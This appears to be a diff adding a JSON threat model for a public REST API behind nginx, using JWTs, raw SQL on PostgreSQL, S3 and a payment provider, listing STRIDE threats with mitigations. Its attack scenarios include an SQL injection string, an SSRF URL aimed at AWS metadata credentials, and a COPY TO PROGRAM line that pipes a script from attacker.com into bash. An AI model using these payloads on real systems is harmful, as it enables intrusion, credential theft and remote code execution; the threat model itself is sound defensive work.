@@ -1,0 +1,378 @@
+{
+  "name": "Public JWT API over Postgres",
+  "summary": "A public REST API behind an nginx reverse proxy serves browser and mobile clients using JWT bearer tokens issued by a separate auth service. The API uses raw SQL queries to a PostgreSQL database for user/order data, stores profile images in an S3 bucket, and calls a third-party payment provider over HTTPS. Main risk themes are SQL injection, JWT misconfiguration, S3 data exposure, and payment manipulation.",
+  "components": [
+    {
+      "name": "Browser Client",
+      "kind": "entity",
+      "description": "",
+      "zone": "Internet"
+    },
+    {
+      "name": "Mobile Client",
+      "kind": "entity",
+      "description": "",
+      "zone": "Internet"
+    },
+    {
+      "name": "nginx Reverse Proxy",
+      "kind": "process",
+      "description": "",
+      "zone": "DMZ"
+    },
+    {
+      "name": "API Server",
+      "kind": "process",
+      "description": "",
+      "zone": "Application"
+    },
+    {
+      "name": "PostgreSQL Database",
+      "kind": "store",
+      "description": "",
+      "zone": "Data"
+    },
+    {
+      "name": "S3 Bucket",
+      "kind": "store",
+      "description": "",
+      "zone": "Data"
+    },
+    {
+      "name": "Auth Service",
+      "kind": "entity",
+      "description": "",
+      "zone": "Auth Service"
+    },
+    {
+      "name": "Third-Party Payment Provider",
+      "kind": "entity",
+      "description": "",
+      "zone": "Third Party"
+    }
+  ],
+  "trust_boundaries": [
+    {
+      "name": "Internet",
+      "description": "Public network where clients reside"
+    },
+    {
+      "name": "DMZ",
+      "description": "nginx reverse proxy exposed to the internet"
+    },
+    {
+      "name": "Application",
+      "description": "Internal network hosting the API server"
+    },
+    {
+      "name": "Data",
+      "description": "Databases and cloud storage (PostgreSQL, S3)"
+    },
+    {
+      "name": "Auth Service",
+      "description": "External identity provider issuing JWTs"
+    },
+    {
+      "name": "Third Party",
+      "description": "External payment processing service"
+    }
+  ],
+  "data_flows": [
+    {
+      "source": "Browser Client",
+      "target": "nginx Reverse Proxy",
+      "label": "HTTPS requests (JWT, parameters, images)"
+    },
+    {
+      "source": "Mobile Client",
+      "target": "nginx Reverse Proxy",
+      "label": "HTTPS requests (JWT, parameters, images)"
+    },
+    {
+      "source": "nginx Reverse Proxy",
+      "target": "API Server",
+      "label": "HTTP forwarded requests"
+    },
+    {
+      "source": "API Server",
+      "target": "PostgreSQL Database",
+      "label": "Raw SQL queries (user/order data)"
+    },
+    {
+      "source": "API Server",
+      "target": "S3 Bucket",
+      "label": "Store/retrieve profile images (HTTPS)"
+    },
+    {
+      "source": "API Server",
+      "target": "Third-Party Payment Provider",
+      "label": "HTTPS payment requests"
+    },
+    {
+      "source": "API Server",
+      "target": "Auth Service",
+      "label": "Fetch JWKS or token verification keys (HTTPS)"
+    }
+  ],
+  "threats": [
+    {
+      "stable_id": "09a464804a15c7ad",
+      "title": "SQL Injection via Raw SQL Queries",
+      "component": "API Server",
+      "stride": "Tampering",
+      "description": "The API builds SQL queries by concatenating user-supplied request parameters, allowing an attacker to inject arbitrary SQL commands.",
+      "attack_scenario": "Attacker sends a request with a crafted parameter containing SQL code (e.g., ' OR 1=1; --) to bypass authentication, extract data, or modify records.",
+      "likelihood": "high",
+      "impact": "high",
+      "severity": "critical",
+      "llm_severity": "critical",
+      "mitigations": [
+        "Use parameterized queries/prepared statements exclusively",
+        "Apply strict input validation",
+        "Enforce least privilege database user",
+        "Use an ORM with safe defaults"
+      ],
+      "penthound_testable": true,
+      "rationale": "High likelihood and critical impact due to direct database access."
+    },
+    {
+      "stable_id": "ce23151d4b91a625",
+      "title": "JWT Token Forgery via Algorithm Confusion",
+      "component": "API Server",
+      "stride": "Spoofing",
+      "description": "The API server may be vulnerable to JWT algorithm confusion attacks, where an attacker crafts a token with the 'none' algorithm or uses a symmetric key when the server expects asymmetric, bypassing signature verification.",
+      "attack_scenario": "Attacker obtains a valid JWT, modifies the header to set 'alg':'none', and sends it to the API. If the server accepts it without verifying signature, the attacker impersonates any user.",
+      "likelihood": "medium",
+      "impact": "high",
+      "severity": "high",
+      "llm_severity": "high",
+      "mitigations": [
+        "Explicitly whitelist allowed algorithms (e.g., RS256)",
+        "Reject tokens with 'none' algorithm",
+        "Validate signature using the trusted public key",
+        "Use a well-vetted JWT library with secure defaults"
+      ],
+      "penthound_testable": true,
+      "rationale": "Medium likelihood + high impact = high severity."
+    },
+    {
+      "stable_id": "b31a0b54adf64418",
+      "title": "Insecure Direct Object Reference (IDOR) via API Parameters",
+      "component": "API Server",
+      "stride": "Elevation of Privilege",
+      "description": "The API may expose endpoints that allow users to access or modify resources belonging to other users by manipulating object IDs in requests, due to missing authorization checks.",
+      "attack_scenario": "Attacker changes the user ID or order ID in a request parameter to access another user's data or orders.",
+      "likelihood": "medium",
+      "impact": "high",
+      "severity": "high",
+      "llm_severity": "high",
+      "mitigations": [
+        "Implement robust authorization checks on every request",
+        "Verify that the authenticated user owns the requested resource",
+        "Use indirect references (e.g., session-based mapping) or random UUIDs"
+      ],
+      "penthound_testable": true,
+      "rationale": "Medium likelihood + high impact = high severity."
+    },
+    {
+      "stable_id": "a68626c571c9c591",
+      "title": "Server-Side Request Forgery (SSRF) via Image Upload URL",
+      "component": "API Server",
+      "stride": "Information Disclosure",
+      "description": "If the API allows users to provide an image URL (instead of uploading a file) and the server fetches that URL, an attacker could supply internal addresses (e.g., AWS metadata service) to steal credentials or access internal services.",
+      "attack_scenario": "Attacker submits a request with an image URL pointing to http://169.254.169.254/latest/meta-data/iam/security-credentials/role, causing the server to fetch and potentially return sensitive data.",
+      "likelihood": "medium",
+      "impact": "high",
+      "severity": "high",
+      "llm_severity": "high",
+      "mitigations": [
+        "Validate and sanitize all user-supplied URLs",
+        "Use an allowlist of permitted domains/schemes",
+        "Block requests to internal IP ranges (RFC 1918, 169.254.0.0/16)",
+        "Disable unnecessary URL schemes (e.g., file://, gopher://)",
+        "Use a dedicated proxy with network restrictions"
+      ],
+      "penthound_testable": true,
+      "rationale": "Medium likelihood + high impact = high severity."
+    },
+    {
+      "stable_id": "65b0f51b06a2396b",
+      "title": "Payment Amount Manipulation",
+      "component": "API Server",
+      "stride": "Tampering",
+      "description": "The API may trust the payment amount provided by the client, allowing an attacker to modify the amount charged to a lower value.",
+      "attack_scenario": "Attacker intercepts the request to initiate a payment and changes the amount parameter from $100 to $1 before it reaches the server.",
+      "likelihood": "medium",
+      "impact": "high",
+      "severity": "high",
+      "llm_severity": "high",
+      "mitigations": [
+        "Always determine the payment amount server-side based on the order total",
+        "Never accept amount from client",
+        "Use idempotency keys to prevent duplicate charges",
+        "Sign payment requests if required by provider"
+      ],
+      "penthound_testable": true,
+      "rationale": "Medium likelihood + high impact = high severity."
+    },
+    {
+      "stable_id": "a53973b2fed83d31",
+      "title": "Sensitive Data Exposure in Logs",
+      "component": "API Server",
+      "stride": "Information Disclosure",
+      "description": "The API may log request details including JWT tokens, credit card numbers, or other sensitive data, which could be exposed if logs are compromised.",
+      "attack_scenario": "An attacker gains access to log files (e.g., via misconfigured storage, log injection, or insider threat) and extracts credentials or PII.",
+      "likelihood": "medium",
+      "impact": "high",
+      "severity": "high",
+      "llm_severity": "high",
+      "mitigations": [
+        "Sanitize logs to mask or remove sensitive fields (e.g., Authorization header, card numbers)",
+        "Use structured logging with redaction",
+        "Restrict log access",
+        "Avoid logging request bodies by default"
+      ],
+      "penthound_testable": false,
+      "rationale": "Medium likelihood + high impact = high severity."
+    },
+    {
+      "stable_id": "4f73edcda006a6e5",
+      "title": "Missing Rate Limiting on Authentication Endpoints",
+      "component": "nginx Reverse Proxy",
+      "stride": "Denial of Service",
+      "description": "The API does not implement rate limiting on login or token validation endpoints, allowing brute-force attacks against user credentials or token guessing.",
+      "attack_scenario": "Attacker uses automated tools to send many login attempts with common passwords, potentially compromising accounts.",
+      "likelihood": "medium",
+      "impact": "high",
+      "severity": "high",
+      "llm_severity": "high",
+      "mitigations": [
+        "Implement rate limiting per IP and per user account",
+        "Use CAPTCHA after repeated failures",
+        "Enforce account lockout policies",
+        "Monitor for unusual patterns"
+      ],
+      "penthound_testable": true,
+      "rationale": "Medium likelihood + high impact = high severity."
+    },
+    {
+      "stable_id": "f068d9be2c03bc96",
+      "title": "S3 Bucket Public Access Misconfiguration",
+      "component": "S3 Bucket",
+      "stride": "Information Disclosure",
+      "description": "The S3 bucket storing profile images may be misconfigured to allow public read access, exposing all uploaded images to anyone.",
+      "attack_scenario": "Attacker enumerates the bucket name (e.g., from image URLs) and accesses objects directly without authentication, downloading private user images.",
+      "likelihood": "medium",
+      "impact": "medium",
+      "severity": "medium",
+      "llm_severity": "medium",
+      "mitigations": [
+        "Ensure S3 bucket is not publicly accessible",
+        "Enable 'Block all public access'",
+        "Use pre-signed URLs for temporary access",
+        "Implement bucket policies that deny public reads"
+      ],
+      "penthound_testable": true,
+      "rationale": "Medium likelihood + medium impact = medium severity."
+    },
+    {
+      "stable_id": "9f215f4b94a8fbf3",
+      "title": "Denial of Service via Large File Upload",
+      "component": "API Server",
+      "stride": "Denial of Service",
+      "description": "The API does not enforce file size limits on profile image uploads, allowing an attacker to upload extremely large files, exhausting server memory, disk, or S3 storage and causing service degradation.",
+      "attack_scenario": "Attacker repeatedly uploads multi-gigabyte files, filling the S3 bucket and causing high costs or API timeouts.",
+      "likelihood": "medium",
+      "impact": "medium",
+      "severity": "medium",
+      "llm_severity": "medium",
+      "mitigations": [
+        "Enforce a strict file size limit (e.g., 5MB) on the server side",
+        "Validate Content-Length header",
+        "Use streaming uploads with size checks",
+        "Implement rate limiting on upload endpoints"
+      ],
+      "penthound_testable": true,
+      "rationale": "Medium likelihood + medium impact = medium severity."
+    },
+    {
+      "stable_id": "d0b3f265780b8442",
+      "title": "Insecure Communication between nginx and API Server",
+      "component": "nginx Reverse Proxy",
+      "stride": "Information Disclosure",
+      "description": "If the connection between nginx and the API server uses plain HTTP, an attacker on the internal network could eavesdrop or modify traffic, including JWT tokens and sensitive data.",
+      "attack_scenario": "An attacker with access to the internal network (e.g., compromised container) sniffs traffic and captures JWT tokens to impersonate users.",
+      "likelihood": "low",
+      "impact": "high",
+      "severity": "medium",
+      "llm_severity": "medium",
+      "mitigations": [
+        "Use HTTPS/TLS for internal communication",
+        "Implement mutual TLS",
+        "Segment network to limit exposure"
+      ],
+      "penthound_testable": false,
+      "rationale": "Low likelihood + high impact = medium severity."
+    },
+    {
+      "stable_id": "bd8b8c27e3b315b1",
+      "title": "SQL Injection Leading to Remote Code Execution",
+      "component": "API Server",
+      "stride": "Elevation of Privilege",
+      "description": "If the database user has sufficient privileges (e.g., superuser or ability to use COPY ... PROGRAM), an SQL injection could allow the attacker to execute operating system commands on the database server.",
+      "attack_scenario": "Attacker exploits SQL injection to run `COPY (SELECT '') TO PROGRAM 'curl http://attacker.com/backdoor.sh | bash'` to gain shell access.",
+      "likelihood": "low",
+      "impact": "high",
+      "severity": "medium",
+      "llm_severity": "high",
+      "mitigations": [
+        "Use a least-privilege database user with only necessary permissions (no superuser, no PROGRAM)",
+        "Disable dangerous functions",
+        "Use parameterized queries to prevent injection"
+      ],
+      "penthound_testable": true,
+      "rationale": "Low likelihood + critical impact = high severity."
+    },
+    {
+      "stable_id": "03e6614825bfe592",
+      "title": "Cross-Site Scripting (XSS) via Uploaded Images",
+      "component": "S3 Bucket",
+      "stride": "Information Disclosure",
+      "description": "If the S3 bucket serves user-uploaded images with inline content-disposition and the API does not validate file types, an attacker could upload an HTML file with JavaScript, which when accessed directly executes in the victim's browser, leading to session theft.",
+      "attack_scenario": "Attacker uploads a file named 'image.html' containing malicious script, then tricks a user into opening the direct S3 URL, stealing their JWT token.",
+      "likelihood": "medium",
+      "impact": "medium",
+      "severity": "medium",
+      "llm_severity": "medium",
+      "mitigations": [
+        "Validate file content type and extension server-side",
+        "Store files with random names and no extension",
+        "Set Content-Disposition to attachment",
+        "Serve images via API with proper Content-Type headers",
+        "Never allow direct public access to user content"
+      ],
+      "penthound_testable": true,
+      "rationale": "Medium likelihood + medium impact = medium severity."
+    },
+    {
+      "stable_id": "d5155e7ba93067e8",
+      "title": "Insufficient Audit Logging",
+      "component": "API Server",
+      "stride": "Repudiation",
+      "description": "The API does not log critical actions such as user login, order creation, payment initiation, and profile changes, making it impossible to trace malicious activity or resolve disputes.",
+      "attack_scenario": "A user denies placing an order, and without logs, the company cannot prove otherwise, leading to financial loss or compliance violations.",
+      "likelihood": "medium",
+      "impact": "medium",
+      "severity": "medium",
+      "llm_severity": "medium",
+      "mitigations": [
+        "Implement comprehensive logging of all security-relevant events with user ID, timestamp, source IP, and action",
+        "Store logs in a tamper-proof centralized system",
+        "Ensure logs are retained per policy"
+      ],
+      "penthound_testable": false,
+      "rationale": "Medium likelihood + medium impact = medium severity."
+    }
+  ],
+  "asset_id": null
+}
